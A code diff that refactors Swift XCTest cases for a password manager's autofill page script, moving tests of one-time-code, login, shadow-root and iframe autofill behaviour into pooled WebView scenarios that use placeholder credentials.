+      try await p.js("document.getElementById('uc1').addEventListener('input', function () { document.getElementById('uc2').focus(); }); 0")
+      let ucActive = try await p.js("document.activeElement && document.activeElement.tagName") as? String
+      XCTAssertEqual(ucActive, "BODY")
+      try await p.js("document.getElementById('uc1').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
+      try await p.until { p.recorder.last("focus")?["field"] as? String == "code" }
+      let ucTok = try XCTUnwrap(p.recorder.last("focus")?["token"] as? String)
+      let ucId = try XCTUnwrap(p.recorder.last("focus")?["fieldId"] as? Int)
+      let ucFocusBeforeFill = p.recorder.all("focus").count
+      let ucReply = try await p.js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                              token: ucTok, code: "48", expectedFieldId: ucId, fromFocus: true))) as? [String: Any]
+      let ucVals = try await p.js("document.getElementById('uc1').value + document.getElementById('uc2').value") as? String
+      XCTAssertEqual(ucReply?["code"] as? Bool, true, "split code auto-advance must keep unfocused-pointer fill intact")
+      XCTAssertEqual(ucVals, "48")
+      try await PageScriptInjection.drainPage(p.webView, ms: 60)
+      XCTAssertEqual(p.recorder.all("focus").count, ucFocusBeforeFill, "completing split code fill on box 2 must not re-announce focus on box 1")
+      // Deleting the last digit in continuation box #uc2 must NOT report #uc2 as a username field.
+      try await p.js("var c2 = document.getElementById('uc2'); c2.value = ''; c2.dispatchEvent(new Event('input', { bubbles: true })); 0")
+      try await PageScriptInjection.drainPage(p.webView, ms: 80)
+      XCTAssertEqual(p.recorder.all("focus").count, ucFocusBeforeFill, "emptying a split-code continuation box must not report username focus")
+      },
 
-    // A split-code form that auto-submits synchronously from an unlabelled final box's input listener must not
-    // record that final digit as a username.
-    try await load("""
-      <form id="fsplitauto" action="javascript:void(0)">
-        <input id="sa1" autocomplete="one-time-code" inputmode="numeric" maxlength="1" style="width:24px;height:20px">
-        <input id="sa2" inputmode="numeric" maxlength="1" style="width:24px;height:20px">
-      </form>
-      """)
-    try await js("document.getElementById('sa2').addEventListener('input', function () { document.getElementById('fsplitauto').requestSubmit(); }); 0")
-    try await js("document.getElementById('sa1').focus(); 0")
-    try await until { self.recorder.last("focus")?["field"] as? String == "code" }
-    let sautoTok = try XCTUnwrap(recorder.last("focus")?["token"] as? String)
-    let sautoId = try XCTUnwrap(recorder.last("focus")?["fieldId"] as? Int)
-    let sautoReply = try await js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                               token: sautoTok, code: "64", expectedFieldId: sautoId, fromFocus: true))) as? [String: Any]
-    XCTAssertEqual(sautoReply?["code"] as? Bool, true)
-    try await PageScriptInjection.drainPage(webView, ms: 80)
-    XCTAssertTrue(recorder.all("username").isEmpty, "auto-submitting from a split-code final box's input handler must not record its digit as a username")
+      // A split-code form that auto-submits synchronously from an unlabelled final box's input listener must not
+      // record that final digit as a username.
+      Self.scenario("""
+        <form id="fsplitauto" action="javascript:void(0)">
+          <input id="sa1" autocomplete="one-time-code" inputmode="numeric" maxlength="1" style="width:24px;height:20px">
+          <input id="sa2" inputmode="numeric" maxlength="1" style="width:24px;height:20px">
+        </form>
+        """) { p in
+      try await p.js("document.getElementById('sa2').addEventListener('input', function () { document.getElementById('fsplitauto').requestSubmit(); }); 0")
+      try await p.js("document.getElementById('sa1').focus(); 0")
+      try await p.until { p.recorder.last("focus")?["field"] as? String == "code" }
+      let sautoTok = try XCTUnwrap(p.recorder.last("focus")?["token"] as? String)
+      let sautoId = try XCTUnwrap(p.recorder.last("focus")?["fieldId"] as? Int)
+      let sautoReply = try await p.js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                                 token: sautoTok, code: "64", expectedFieldId: sautoId, fromFocus: true))) as? [String: Any]
+      XCTAssertEqual(sautoReply?["code"] as? Bool, true)
+      try await PageScriptInjection.drainPage(p.webView, ms: 80)
+      XCTAssertTrue(p.recorder.all("username").isEmpty, "auto-submitting from a split-code final box's input handler must not record its digit as a username")
+      },
 
-    // Split-code widgets where every box carries autocomplete="one-time-code" must not open a picker on continuation boxes.
-    try await load("""
-      <form id="fallotc" action="javascript:void(0)">
-        <input id="ao1" autocomplete="one-time-code" inputmode="numeric" maxlength="1" style="width:24px;height:20px">
-        <input id="ao2" autocomplete="one-time-code" inputmode="numeric" maxlength="1" style="width:24px;height:20px">
-      </form>
-      """)
-    try await js("document.getElementById('ao2').focus(); 0")
-    try await PageScriptInjection.drainPage(webView, ms: 100)
-    XCTAssertTrue(recorder.all("focus").isEmpty, "focusing a continuation one-time-code box before fill must not open a picker")
-    try await js("document.getElementById('ao1').focus(); 0")
-    try await until { self.recorder.last("focus")?["field"] as? String == "code" }
-    let aoTok = try XCTUnwrap(recorder.last("focus")?["token"] as? String)
-    let aoId1 = try XCTUnwrap(recorder.last("focus")?["fieldId"] as? Int)
-    let aoReply1 = try await js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                             token: aoTok, code: "73", expectedFieldId: aoId1, fromFocus: true))) as? [String: Any]
-    XCTAssertEqual(aoReply1?["code"] as? Bool, true)
-    let aoFocusAfterFill = recorder.all("focus").count
-    try await js("""
-      var a2 = document.getElementById('ao2');
-      a2.focus();
-      a2.value = '';
-      a2.dispatchEvent(new Event('input', { bubbles: true }));
-      a2.dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0
-      """)
-    try await PageScriptInjection.drainPage(webView, ms: 100)
-    XCTAssertEqual(recorder.all("focus").count, aoFocusAfterFill, "focusing, clearing, or clicking a continuation one-time-code box must not open a picker")
-    try await js("var a1 = document.getElementById('ao1'); a1.value = ''; a1.focus(); 0")
-    try await until { self.recorder.all("focus").count > aoFocusAfterFill && self.recorder.last("focus")?["field"] as? String == "code" }
-    let aoId2 = try XCTUnwrap(recorder.last("focus")?["fieldId"] as? Int)
-    let aoReply2 = try await js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                             token: aoTok, code: "91", expectedFieldId: aoId2, fromFocus: true))) as? [String: Any]
-    let aoVals2 = try await js("document.getElementById('ao1').value + document.getElementById('ao2').value") as? String
-    XCTAssertEqual(aoReply2?["code"] as? Bool, true, "leading one-time-code box must still open a picker and fill all boxes")
-    XCTAssertEqual(aoVals2, "91")
+      // Split-code widgets where every box carries autocomplete="one-time-code" must not open a picker on continuation boxes.
+      Self.scenario("""
+        <form id="fallotc" action="javascript:void(0)">
+          <input id="ao1" autocomplete="one-time-code" inputmode="numeric" maxlength="1" style="width:24px;height:20px">
+          <input id="ao2" autocomplete="one-time-code" inputmode="numeric" maxlength="1" style="width:24px;height:20px">
+        </form>
+        """) { p in
+      try await p.js("document.getElementById('ao2').focus(); 0")
+      try await PageScriptInjection.drainPage(p.webView, ms: 100)
+      XCTAssertTrue(p.recorder.all("focus").isEmpty, "focusing a continuation one-time-code box before fill must not open a picker")
+      try await p.js("document.getElementById('ao1').focus(); 0")
+      try await p.until { p.recorder.last("focus")?["field"] as? String == "code" }
+      let aoTok = try XCTUnwrap(p.recorder.last("focus")?["token"] as? String)
+      let aoId1 = try XCTUnwrap(p.recorder.last("focus")?["fieldId"] as? Int)
+      let aoReply1 = try await p.js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                               token: aoTok, code: "73", expectedFieldId: aoId1, fromFocus: true))) as? [String: Any]
+      XCTAssertEqual(aoReply1?["code"] as? Bool, true)
+      let aoFocusAfterFill = p.recorder.all("focus").count
+      try await p.js("""
+        var a2 = document.getElementById('ao2');
+        a2.focus();
+        a2.value = '';
+        a2.dispatchEvent(new Event('input', { bubbles: true }));
+        a2.dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0
+        """)
+      try await PageScriptInjection.drainPage(p.webView, ms: 100)
+      XCTAssertEqual(p.recorder.all("focus").count, aoFocusAfterFill, "focusing, clearing, or clicking a continuation one-time-code box must not open a picker")
+      try await p.js("var a1 = document.getElementById('ao1'); a1.value = ''; a1.focus(); 0")
+      try await p.until { p.recorder.all("focus").count > aoFocusAfterFill && p.recorder.last("focus")?["field"] as? String == "code" }
+      let aoId2 = try XCTUnwrap(p.recorder.last("focus")?["fieldId"] as? Int)
+      let aoReply2 = try await p.js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                               token: aoTok, code: "91", expectedFieldId: aoId2, fromFocus: true))) as? [String: Any]
+      let aoVals2 = try await p.js("document.getElementById('ao1').value + document.getElementById('ao2').value") as? String
+      XCTAssertEqual(aoReply2?["code"] as? Bool, true, "leading one-time-code box must still open a picker and fill all boxes")
+      XCTAssertEqual(aoVals2, "91")
+      },
 
-    try await load("""
-      <form id="fptrlogin" action="javascript:void(0)">
-        <input id="uu" name="username" autocomplete="username" style="width:150px;height:20px">
-        <input id="up" type="password" autocomplete="current-password" style="width:150px;height:20px">
-      </form>
-      """)
-    try await until { self.recorder.last("fields") != nil }
-    try await js("document.getElementById('uu').addEventListener('input', function () { document.getElementById('up').focus(); }); 0")
-    let ulActive = try await js("document.activeElement && document.activeElement.tagName") as? String
-    XCTAssertEqual(ulActive, "BODY")
-    try await js("document.getElementById('uu').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
-    try await until { self.recorder.last("focus")?["field"] as? String == "username" }
-    let ulTok = try XCTUnwrap(recorder.last("focus")?["token"] as? String)
-    let ulId = try XCTUnwrap(recorder.last("focus")?["fieldId"] as? Int)
-    let ulFocusBefore = recorder.all("focus").count
-    let ulReply = try await js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                        token: ulTok, username: "alice@example.com", password: "s3cret!",
-                                                                        expectedFieldId: ulId, fromFocus: true))) as? [String: Any]
-    let ulU = try await js("document.getElementById('uu').value") as? String
-    let ulP = try await js("document.getElementById('up').value") as? String
-    XCTAssertEqual(ulReply?["user"] as? Bool, true)
-    XCTAssertEqual(ulReply?["pass"] as? Bool, true, "username->password auto-advance must keep unfocused-pointer login fill intact")
-    XCTAssertEqual(ulU, "alice@example.com")
-    XCTAssertEqual(ulP, "s3cret!")
-    // After auto-advance lands focus on #up, the script must publish #up's focus so a second account pick succeeds.
-    try await until { self.recorder.all("focus").count > ulFocusBefore && self.recorder.last("focus")?["field"] as? String == "password" }
-    let ulPassId = try XCTUnwrap(recorder.last("focus")?["fieldId"] as? Int)
-    let ulReply2 = try await js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                         token: ulTok, username: "bob@example.com", password: "second-pw!",
-                                                                         expectedFieldId: ulPassId, fromFocus: true))) as? [String: Any]
-    let ulU2 = try await js("document.getElementById('uu').value") as? String
-    let ulP2 = try await js("document.getElementById('up').value") as? String
-    XCTAssertEqual(ulReply2?["user"] as? Bool, true, "second account selection after auto-advance must fill username")
-    XCTAssertEqual(ulReply2?["pass"] as? Bool, true, "second account selection after auto-advance must fill password")
-    XCTAssertEqual(ulU2, "bob@example.com")
-    XCTAssertEqual(ulP2, "second-pw!")
+      Self.scenario("""
+        <form id="fptrlogin" action="javascript:void(0)">
+          <input id="uu" name="username" autocomplete="username" style="width:150px;height:20px">
+          <input id="up" type="password" autocomplete="current-password" style="width:150px;height:20px">
+        </form>
+        """) { p in
+      try await p.until { p.recorder.last("fields") != nil }
+      try await p.js("document.getElementById('uu').addEventListener('input', function () { document.getElementById('up').focus(); }); 0")
+      let ulActive = try await p.js("document.activeElement && document.activeElement.tagName") as? String
+      XCTAssertEqual(ulActive, "BODY")
+      try await p.js("document.getElementById('uu').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
+      try await p.until { p.recorder.last("focus")?["field"] as? String == "username" }
+      let ulTok = try XCTUnwrap(p.recorder.last("focus")?["token"] as? String)
+      let ulId = try XCTUnwrap(p.recorder.last("focus")?["fieldId"] as? Int)
+      let ulFocusBefore = p.recorder.all("focus").count
+      let ulReply = try await p.js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                          token: ulTok, username: "alice@example.com", password: "s3cret!",
+                                                                          expectedFieldId: ulId, fromFocus: true))) as? [String: Any]
+      let ulU = try await p.js("document.getElementById('uu').value") as? String
+      let ulP = try await p.js("document.getElementById('up').value") as? String
+      XCTAssertEqual(ulReply?["user"] as? Bool, true)
+      XCTAssertEqual(ulReply?["pass"] as? Bool, true, "username->password auto-advance must keep unfocused-pointer login fill intact")
+      XCTAssertEqual(ulU, "alice@example.com")
+      XCTAssertEqual(ulP, "s3cret!")
+      // After auto-advance lands focus on #up, the script must publish #up's focus so a second account pick succeeds.
+      try await p.until { p.recorder.all("focus").count > ulFocusBefore && p.recorder.last("focus")?["field"] as? String == "password" }
+      let ulPassId = try XCTUnwrap(p.recorder.last("focus")?["fieldId"] as? Int)
+      let ulReply2 = try await p.js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                           token: ulTok, username: "bob@example.com", password: "second-pw!",
+                                                                           expectedFieldId: ulPassId, fromFocus: true))) as? [String: Any]
+      let ulU2 = try await p.js("document.getElementById('uu').value") as? String
+      let ulP2 = try await p.js("document.getElementById('up').value") as? String
+      XCTAssertEqual(ulReply2?["user"] as? Bool, true, "second account selection after auto-advance must fill username")
+      XCTAssertEqual(ulReply2?["pass"] as? Bool, true, "second account selection after auto-advance must fill password")
+      XCTAssertEqual(ulU2, "bob@example.com")
+      XCTAssertEqual(ulP2, "second-pw!")
+      },
 
-    // Self-focusing password input inside its own input handler under unfocused pointerdown fills cleanly
-    // and remains eligible for a subsequent fill while focused.
-    try await load("""
-      <form id="fselfp" action="javascript:void(0)">
-        <input id="selfp" type="password" autocomplete="current-password" style="width:150px;height:20px">
-      </form>
-      """)
-    try await until { self.recorder.last("fields")?["hasPassword"] as? Bool == true }
-    try await js("var sp = document.getElementById('selfp'); sp.addEventListener('input', function () { sp.focus(); }); 0")
-    try await js("document.getElementById('selfp').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
-    try await until { self.recorder.last("focus")?["field"] as? String == "password" }
-    let selfTok = try XCTUnwrap(recorder.last("focus")?["token"] as? String)
-    let selfId = try XCTUnwrap(recorder.last("focus")?["fieldId"] as? Int)
-    let selfReply = try await js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                          token: selfTok, username: "", password: "self-focused-pw",
-                                                                          expectedFieldId: selfId, fromFocus: true))) as? [String: Any]
-    XCTAssertEqual(selfReply?["pass"] as? Bool, true)
-    let selfReply2 = try await js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                           token: selfTok, username: "", password: "self-focused-pw-2",
-                                                                           expectedFieldId: selfId, fromFocus: true))) as? [String: Any]
-    let selfVal2 = try await js("document.getElementById('selfp').value") as? String
-    XCTAssertEqual(selfReply2?["pass"] as? Bool, true)
-    XCTAssertEqual(selfVal2, "self-focused-pw-2")
+      // Self-focusing password input inside its own input handler under unfocused pointerdown fills cleanly
+      // and remains eligible for a subsequent fill while focused.
+      Self.scenario("""
+        <form id="fselfp" action="javascript:void(0)">
+          <input id="selfp" type="password" autocomplete="current-password" style="width:150px;height:20px">
+        </form>
+        """) { p in
+      try await p.until { p.recorder.last("fields")?["hasPassword"] as? Bool == true }
+      try await p.js("var sp = document.getElementById('selfp'); sp.addEventListener('input', function () { sp.focus(); }); 0")
+      try await p.js("document.getElementById('selfp').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
+      try await p.until { p.recorder.last("focus")?["field"] as? String == "password" }
+      let selfTok = try XCTUnwrap(p.recorder.last("focus")?["token"] as? String)
+      let selfId = try XCTUnwrap(p.recorder.last("focus")?["fieldId"] as? Int)
+      let selfReply = try await p.js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                            token: selfTok, username: "", password: "self-focused-pw",
+                                                                            expectedFieldId: selfId, fromFocus: true))) as? [String: Any]
+      XCTAssertEqual(selfReply?["pass"] as? Bool, true)
+      let selfReply2 = try await p.js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                             token: selfTok, username: "", password: "self-focused-pw-2",
+                                                                             expectedFieldId: selfId, fromFocus: true))) as? [String: Any]
+      let selfVal2 = try await p.js("document.getElementById('selfp').value") as? String
+      XCTAssertEqual(selfReply2?["pass"] as? Bool, true)
+      XCTAssertEqual(selfVal2, "self-focused-pw-2")
+      },
 
-    // 63. Layout shift while an unfocused-pointer picker is open preserves unfocusedPointer, and leaving a reported
-    // password-only field from an unfocused pointerdown republishes a fresh title-bar fieldId.
-    try await load("""
-      <form id="ffshift" action="javascript:void(0)">
-        <input id="fshift" autocomplete="one-time-code" inputmode="numeric" maxlength="6" style="width:120px;height:20px">
-      </form>
-      """)
-    let shiftActive1 = try await js("document.activeElement && document.activeElement.tagName") as? String
-    XCTAssertEqual(shiftActive1, "BODY")
-    try await js("document.getElementById('fshift').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
-    try await until { self.recorder.last("focus")?["field"] as? String == "code" }
-    let shiftTok = try XCTUnwrap(recorder.last("focus")?["token"] as? String)
-    try await dispatch(.list(origin: "https://login.example.com", token: shiftTok, showing: true, highlighted: true))
-    func focusRectX(_ message: [String: Any]?) -> Double { ((message?["rect"] as? [String: Any])?["x"] as? NSNumber)?.doubleValue ?? -1 }
-    try await js("document.getElementById('ffshift').style.marginLeft = '200px'; 0")
-    try await until { focusRectX(self.recorder.last("focus")) > 200 }
-    let shiftActive2 = try await js("document.activeElement && document.activeElement.tagName") as? String
-    XCTAssertEqual(shiftActive2, "BODY")
-    let shiftId2 = try XCTUnwrap(recorder.last("focus")?["fieldId"] as? Int)
-    let shiftReply = try await js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                               token: shiftTok, code: "778899", expectedFieldId: shiftId2, fromFocus: true))) as? [String: Any]
-    let shiftVal = try await js("document.getElementById('fshift').value") as? String
-    XCTAssertEqual(shiftReply?["code"] as? Bool, true, "layout shift under open unfocused-pointer picker must preserve fill eligibility")
-    XCTAssertEqual(shiftVal, "778899")
+      // 63. Layout shift while an unfocused-pointer picker is open preserves unfocusedPointer, and leaving a reported
+      // password-only field from an unfocused pointerdown republishes a fresh title-bar fieldId.
+      Self.scenario("""
+        <form id="ffshift" action="javascript:void(0)">
+          <input id="fshift" autocomplete="one-time-code" inputmode="numeric" maxlength="6" style="width:120px;height:20px">
+        </form>
+        """) { p in
+      let shiftActive1 = try await p.js("document.activeElement && document.activeElement.tagName") as? String
+      XCTAssertEqual(shiftActive1, "BODY")
+      try await p.js("document.getElementById('fshift').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
+      try await p.until { p.recorder.last("focus")?["field"] as? String == "code" }
+      let shiftTok = try XCTUnwrap(p.recorder.last("focus")?["token"] as? String)
+      try await p.dispatch(.list(origin: "https://login.example.com", token: shiftTok, showing: true, highlighted: true))
+      func focusRectX(_ message: [String: Any]?) -> Double { ((message?["rect"] as? [String: Any])?["x"] as? NSNumber)?.doubleValue ?? -1 }
+      try await p.js("document.getElementById('ffshift').style.marginLeft = '200px'; 0")
+      try await p.until { focusRectX(p.recorder.last("focus")) > 200 }
+      let shiftActive2 = try await p.js("document.activeElement && document.activeElement.tagName") as? String
+      XCTAssertEqual(shiftActive2, "BODY")
+      let shiftId2 = try XCTUnwrap(p.recorder.last("focus")?["fieldId"] as? Int)
+      let shiftReply = try await p.js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                                 token: shiftTok, code: "778899", expectedFieldId: shiftId2, fromFocus: true))) as? [String: Any]
+      let shiftVal = try await p.js("document.getElementById('fshift').value") as? String
+      XCTAssertEqual(shiftReply?["code"] as? Bool, true, "layout shift under open unfocused-pointer picker must preserve fill eligibility")
+      XCTAssertEqual(shiftVal, "778899")
+      },
 
-    try await load("""
-      <form id="fpwonly" action="javascript:void(0)">
-        <input id="pwonly" type="password" autocomplete="current-password" style="width:150px;height:20px">
-        <button id="pwbtn" type="button" tabindex="0">Info</button>
-      </form>
-      """)
-    try await until { self.recorder.last("fields")?["hasPassword"] as? Bool == true }
-    let pwoTok = try XCTUnwrap(recorder.last("fields")?["token"] as? String)
-    let pwoId1 = try XCTUnwrap(recorder.last("fields")?["fieldId"] as? Int)
-    let pwoActive = try await js("document.activeElement && document.activeElement.tagName") as? String
-    XCTAssertEqual(pwoActive, "BODY")
-    try await js("document.getElementById('pwonly').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
-    try await until { self.recorder.last("focus")?["field"] as? String == "password" }
-    let pwoFieldsBefore = recorder.all("fields").count
-    try await js("document.getElementById('pwbtn').focus(); 0")
-    try await until { self.recorder.all("fields").count > pwoFieldsBefore }
-    let pwoId2 = try XCTUnwrap(recorder.last("fields")?["fieldId"] as? Int)
-    XCTAssertGreaterThan(pwoId2, pwoId1, "leaving unfocused pointerdown on reported password field must republish a fresh fieldId")
-    let pwoStale = try await js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                         token: pwoTok, username: "", password: "stale",
-                                                                         expectedFieldId: pwoId1, fromFocus: false))) as? [String: Any]
-    XCTAssertEqual(pwoStale?["pass"] as? Bool, false, "retired fieldId must remain rejected")
-    let pwoFresh = try await js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                         token: pwoTok, username: "", password: "pw-only-secret",
-                                                                         expectedFieldId: pwoId2, fromFocus: false))) as? [String: Any]
-    let pwoVal = try await js("document.getElementById('pwonly').value") as? String
-    XCTAssertEqual(pwoFresh?["pass"] as? Bool, true, "republished title-bar fieldId must fill the password-only field")
-    XCTAssertEqual(pwoVal, "pw-only-secret")
+      Self.scenario("""
+        <form id="fpwonly" action="javascript:void(0)">
+          <input id="pwonly" type="password" autocomplete="current-password" style="width:150px;height:20px">
+          <button id="pwbtn" type="button" tabindex="0">Info</button>
+        </form>
+        """) { p in
+      try await p.until { p.recorder.last("fields")?["hasPassword"] as? Bool == true }
+      let pwoTok = try XCTUnwrap(p.recorder.last("fields")?["token"] as? String)
+      let pwoId1 = try XCTUnwrap(p.recorder.last("fields")?["fieldId"] as? Int)
+      let pwoActive = try await p.js("document.activeElement && document.activeElement.tagName") as? String
+      XCTAssertEqual(pwoActive, "BODY")
+      try await p.js("document.getElementById('pwonly').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
+      try await p.until { p.recorder.last("focus")?["field"] as? String == "password" }
+      let pwoFieldsBefore = p.recorder.all("fields").count
+      try await p.js("document.getElementById('pwbtn').focus(); 0")
+      try await p.until { p.recorder.all("fields").count > pwoFieldsBefore }
+      let pwoId2 = try XCTUnwrap(p.recorder.last("fields")?["fieldId"] as? Int)
+      XCTAssertGreaterThan(pwoId2, pwoId1, "leaving unfocused pointerdown on reported password field must republish a fresh fieldId")
+      let pwoStale = try await p.js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                           token: pwoTok, username: "", password: "stale",
+                                                                           expectedFieldId: pwoId1, fromFocus: false))) as? [String: Any]
+      XCTAssertEqual(pwoStale?["pass"] as? Bool, false, "retired fieldId must remain rejected")
+      let pwoFresh = try await p.js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                           token: pwoTok, username: "", password: "pw-only-secret",
+                                                                           expectedFieldId: pwoId2, fromFocus: false))) as? [String: Any]
+      let pwoVal = try await p.js("document.getElementById('pwonly').value") as? String
+      XCTAssertEqual(pwoFresh?["pass"] as? Bool, true, "republished title-bar fieldId must fill the password-only field")
+      XCTAssertEqual(pwoVal, "pw-only-secret")
+      },
+    ])
   }
 
   func testHardeningShadowWeakRefsSubframePointerAndAdoptedInputs() async throws {
-    // 64. A password added to a shadow root previously visited through a button is discovered via watchedRootList WeakRefs.
-    try await load("<div id=\"shpw\"></div>")
-    try await js("""
-      var host = document.getElementById('shpw');
-      var sr = host.attachShadow({ mode: 'open' });
-      sr.innerHTML = '<button id="shpwbtn" type="button" tabindex="0">Show</button>';
-      sr.getElementById('shpwbtn').focus();
-      window.__shpwRoot = sr; 0
-      """)
-    try await PageScriptInjection.drainPage(webView, ms: 120)
-    XCTAssertNil(recorder.last("fields"), "button-only shadow root must not announce login fields")
-    try await js("""
-      var f = document.createElement('form');
-      f.action = 'javascript:void(0)';
-      var p = document.createElement('input');
-      p.id = 'shpwfield';
-      p.type = 'password';
-      p.style.cssText = 'width:150px;height:20px';
-      f.appendChild(p);
-      window.__shpwRoot.appendChild(f);
-      var bump = document.createElement('div');
-      bump.id = 'shpwmut';
-      document.body.appendChild(bump); 0
-      """)
-    try await until { self.recorder.last("fields")?["hasPassword"] as? Bool == true }
+    try await DOMTestWebViewPool.runScenarios([
+      // 64. A password added to a shadow root previously visited through a button is discovered via watchedRootList WeakRefs.
+      Self.scenario("<div id=\"shpw\"></div>") { p in
+      try await p.js("""
+        var host = document.getElementById('shpw');
+        var sr = host.attachShadow({ mode: 'open' });
+        sr.innerHTML = '<button id="shpwbtn" type="button" tabindex="0">Show</button>';
+        sr.getElementById('shpwbtn').focus();
+        window.__shpwRoot = sr; 0
+        """)
+      try await PageScriptInjection.drainPage(p.webView, ms: 120)
+      XCTAssertNil(p.recorder.last("fields"), "button-only shadow root must not announce login fields")
+      try await p.js("""
+        var f = document.createElement('form');
+        f.action = 'javascript:void(0)';
+        var p = document.createElement('input');
+        p.id = 'shpwfield';
+        p.type = 'password';
+        p.style.cssText = 'width:150px;height:20px';
+        f.appendChild(p);
+        window.__shpwRoot.appendChild(f);
+        var bump = document.createElement('div');
+        bump.id = 'shpwmut';
+        document.body.appendChild(bump); 0
+        """)
+      try await p.until { p.recorder.last("fields")?["hasPassword"] as? Bool == true }
+      },
 
-    // 65. Subframes require genuine live focus for pointerdown suggestions (never unfocusedPointer),
-    // focusing inside a child iframe invalidates a main-frame unfocused-pointer selection, and blurring a focused button
-    // during pointerdown still allows top-frame unfocused-pointer fill.
-    try await load("""
-      <form id="ftop" action="javascript:void(0)">
-        <input id="topc" autocomplete="one-time-code" inputmode="numeric" maxlength="6" style="width:120px;height:20px">
-        <button id="topbtn" type="button" tabindex="0">Top</button>
-      </form>
-      <iframe id="cf" style="width:300px;height:120px;border:0"
-        srcdoc="<form id='cf1' action='javascript:void(0)'><input id='cfc' autocomplete='one-time-code' inputmode='numeric' maxlength='6' style='width:120px;height:20px'><button id='cfbtn' type='button' tabindex='0'>Child</button></form><form id='cf2' action='javascript:void(0)'><input id='cfp1' type='password' style='width:120px;height:20px'></form><form id='cf3' action='javascript:void(0)'><input id='cfp2' type='password' style='width:120px;height:20px'></form>"></iframe>
-      """)
-    for _ in 0..<100 {
-      if (try? await js("document.getElementById('cf').contentDocument && document.getElementById('cf').contentDocument.getElementById('cfp2') ? 1 : 0") as? Int) == 1 { break }
-      try await Task.sleep(for: .milliseconds(20))
-    }
-    // 65a. Unfocused pointerdown inside a child iframe does not announce focus, and an unfocused pointerdown on a
-    // second iframe field while the first keeps focus must not overwrite the watched field or break its fill.
-    try await js("document.getElementById('cf').contentDocument.getElementById('cfc').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
-    try await PageScriptInjection.drainPage(webView, ms: 120)
-    let subUnfocusedCount = recorder.all("focus").filter { !$0.isMainFrame }.count
-    XCTAssertEqual(subUnfocusedCount, 0, "unfocused pointerdown in a subframe must not announce focus")
+      // 65. Subframes require genuine live focus for pointerdown suggestions (never unfocusedPointer),
+      // focusing inside a child iframe invalidates a main-frame unfocused-pointer selection, and blurring a focused button
+      // during pointerdown still allows top-frame unfocused-pointer fill.
+      Self.scenario("""
+        <form id="ftop" action="javascript:void(0)">
+          <input id="topc" autocomplete="one-time-code" inputmode="numeric" maxlength="6" style="width:120px;height:20px">
+          <button id="topbtn" type="button" tabindex="0">Top</button>
+        </form>
+        <iframe id="cf" style="width:300px;height:120px;border:0"
+          srcdoc="<form id='cf1' action='javascript:void(0)'><input id='cfc' autocomplete='one-time-code' inputmode='numeric' maxlength='6' style='width:120px;height:20px'><button id='cfbtn' type='button' tabindex='0'>Child</button></form><form id='cf2' action='javascript:void(0)'><input id='cfp1' type='password' style='width:120px;height:20px'></form><form id='cf3' action='javascript:void(0)'><input id='cfp2' type='password' style='width:120px;height:20px'></form>"></iframe>
+        """) { p in
+      for _ in 0..<100 {
+        if (try? await p.js("document.getElementById('cf').contentDocument && document.getElementById('cf').contentDocument.getElementById('cfp2') ? 1 : 0") as? Int) == 1 { break }
+        try await Task.sleep(for: .milliseconds(20))
+      }
+      // 65a. Unfocused pointerdown inside a child iframe does not announce focus, and an unfocused pointerdown on a
+      // second iframe field while the first keeps focus must not overwrite the watched field or break its fill.
+      try await p.js("document.getElementById('cf').contentDocument.getElementById('cfc').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
+      try await PageScriptInjection.drainPage(p.webView, ms: 120)
+      let subUnfocusedCount = p.recorder.all("focus").filter { !$0.isMainFrame }.count
+      XCTAssertEqual(subUnfocusedCount, 0, "unfocused pointerdown in a subframe must not announce focus")
 
